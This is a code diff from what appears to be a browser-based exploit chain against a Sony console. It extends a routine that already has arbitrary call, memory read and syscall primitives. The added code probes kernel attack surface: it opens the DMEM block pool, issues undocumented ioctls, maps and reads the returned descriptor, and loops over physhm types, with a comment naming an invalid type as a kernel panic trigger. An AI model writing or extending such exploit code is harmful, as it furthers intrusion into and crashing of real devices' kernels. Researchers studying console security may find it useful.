@@ -1418,14 +1418,92 @@ async function attempt(ctx, opts) {
           say(_ppl); STATE.surfLines.push(_ppl);
         } catch(_ppe) { say("[surf-ext] physhm ex: " + _ppe.message); } }
 
-        // 653 blockpool_open — Sony DMEM pool
+        // 653 blockpool_open — Sony DMEM pool — run9: returned fd=210 (valid fd!)
+        // run10: probe ioctl+mmap before closing
         if (_extFound[653] !== undefined) { try {
           const _bpsa = _lk2.add32(_extFound[653]);
           const _bpr = host().callAddr(_bpsa, [0, 0, 0]).i32;
           const _bpl = "[surf-ext] blockpool(653) rv=" + _bpr + " e=" + host().errno();
           say(_bpl); STATE.surfLines.push(_bpl);
-          if (_bpr >= 0) sc(S.close, _bpr);
-        } catch(_bpe) { say("[surf-ext] blockpool ex: " + _bpe.message); } }
+          if (_bpr >= 0) {
+            // FIONBIO — universal ioctl, tests if ioctls are sandbox-gated on this fd
+            const _bpfb = alloc(4); _bpfb.dv.setInt32(0, 1, true);
+            const _bpfi = sc(S.ioctl, _bpr, 0x8004667e, _bpfb.at).i32;
+            const _bpfil = "[bp] FIONBIO rv=" + _bpfi + " e=" + host().errno();
+            say(_bpfil); STATE.surfLines.push(_bpfil);
+
+            // DIRECT_MEMORY_QUERY 0xc010a406 — struct { paddr:i64, flags:i32, _pad:i32 } 16 bytes
+            const _bpqs = alloc(16); wipe(_bpqs, 16);
+            const _bpqi = sc(S.ioctl, _bpr, 0xc010a406, _bpqs.at).i32;
+            const _bpql = "[bp] DMEM_QUERY rv=" + _bpqi + " e=" + host().errno();
+            say(_bpql); STATE.surfLines.push(_bpql);
+
+            // DIRECT_MEMORY_GET_AVAILABLE 0x40102435 — 2 i64 out params (avail + total)
+            const _bpas = alloc(16); wipe(_bpas, 16);
+            const _bpai = sc(S.ioctl, _bpr, 0x40102435, _bpas.at).i32;
+            const _bpal = "[bp] DMEM_GET_AVAIL rv=" + _bpai + " e=" + host().errno();
+            say(_bpal); STATE.surfLines.push(_bpal);
+            if (_bpai === 0) {
+              const _avlo = _bpas.dv.getUint32(0, true);
+              const _avhi = _bpas.dv.getUint32(4, true);
+              const _tlo  = _bpas.dv.getUint32(8, true);
+              const _thi  = _bpas.dv.getUint32(12, true);
+              const _avl2 = "[bp] avail=0x" + _avhi.toString(16) + _avlo.toString(16).padStart(8,'0')
+                          + " total=0x" + _thi.toString(16) + _tlo.toString(16).padStart(8,'0');
+              say(_avl2); STATE.surfLines.push(_avl2);
+            }
+
+            // mmap PROT_NONE MAP_SHARED — does the fd support mmap at all?
+            const _bpmm0 = sc(S.mmap, 0, 0x200000, 0, 1, _bpr, 0);
+            const _bpml0 = "[bp] mmap(PROT_NONE,size=2MB) lo=0x" + (_bpmm0.lo >>> 0).toString(16) + " e=" + host().errno();
+            say(_bpml0); STATE.surfLines.push(_bpml0);
+            if ((_bpmm0.lo >>> 0) !== 0xffffffff) {
+              // got a mapping — try to read the first 8 bytes
+              try {
+                const _bprd = host().p.read8(_bpmm0);
+                const _bprl = "[bp] mmap-read[0] lo=0x" + _bprd.low.toString(16) + " hi=0x" + (_bprd.hi >>> 0).toString(16);
+                say(_bprl); STATE.surfLines.push(_bprl);
+              } catch(_bpre) { say("[bp] mmap-read ex: " + _bpre.message); }
+            }
+
+            // mmap PROT_READ MAP_SHARED
+            const _bpmm1 = sc(S.mmap, 0, 0x200000, 1, 1, _bpr, 0);
+            const _bpml1 = "[bp] mmap(PROT_READ,size=2MB) lo=0x" + (_bpmm1.lo >>> 0).toString(16) + " e=" + host().errno();
+            say(_bpml1); STATE.surfLines.push(_bpml1);
+
+            sc(S.close, _bpr);
+          }
+        } catch(_bpe) {
+          const _bpel = "[bp] blockpool ex: " + _bpe.message;
+          say(_bpel); STATE.surfLines.push(_bpel);
+        } }
+
+        // physhm(629) types 0,1,2,3 — type=0xb is intentionally invalid (panic trigger)
+        // struct physhm_param { uint32 type; ... } 32 bytes
+        if (_extFound[629] !== undefined) { try {
+          const _phsa2 = _lk2.add32(_extFound[629]);
+          for (let _pt2 = 0; _pt2 <= 3; _pt2++) {
+            const _ppa2 = alloc(32); wipe(_ppa2, 32);
+            _ppa2.dv.setUint32(0, _pt2, true);
+            const _ppr2 = host().callAddr(_phsa2, [_ppa2.at, 0x200000, 0]).i32;
+            const _ppl2 = "[phys] physhm(629) type=" + _pt2 + " rv=" + _ppr2 + " e=" + host().errno();
+            say(_ppl2); STATE.surfLines.push(_ppl2);
+            if (_ppr2 >= 0) { sc(S.close, _ppr2); break; }
+            // stop if we hit something other than EINVAL/EPERM
+            const _pperr = host().errno();
+            if (_pperr !== 22 && _pperr !== 1 && _pperr !== 78) break;
+          }
+        } catch(_ppe2) { say("[phys] physhm ex: " + _ppe2.message); } }
+
+        // vmquery(547) with real args: query_memory_protection(addr, len, prot_out, flags)
+        // try with the libkernelBase address (known mapped, known readable)
+        if (_extFound[547] !== undefined) { try {
+          const _qsa2 = _lk2.add32(_extFound[547]);
+          const _qprot = alloc(4); wipe(_qprot, 4);
+          const _qr2 = host().callAddr(_qsa2, [_lk2, 0x1000, _qprot.at, 0]).i32;
+          const _ql2 = "[vm] vmquery(547) lkBase rv=" + _qr2 + " prot=0x" + _qprot.dv.getUint32(0,true).toString(16) + " e=" + host().errno();
+          say(_ql2); STATE.surfLines.push(_ql2);
+        } catch(_qe2) { say("[vm] vmquery ex: " + _qe2.message); } }
 
         // 547 query_memory_protection
         if (_extFound[547] !== undefined) { try {
